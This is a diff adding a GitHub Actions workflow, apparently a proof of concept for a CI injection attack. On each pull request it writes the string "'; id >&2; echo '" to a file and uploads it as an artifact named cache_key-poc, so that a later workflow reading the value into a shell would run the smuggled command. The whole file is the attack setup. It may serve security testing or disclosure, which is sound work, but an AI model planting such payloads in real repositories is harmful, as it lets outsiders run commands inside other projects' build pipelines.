@@ -1,0 +1,15 @@
+name: CI
+on:
+  pull_request:
+jobs:
+  upload:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Create payload
+        run: |
+          printf "%s" "'; id >&2; echo '" > /tmp/cache_key.txt
+      - name: Upload artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: cache_key-poc
+          path: /tmp/cache_key.txt
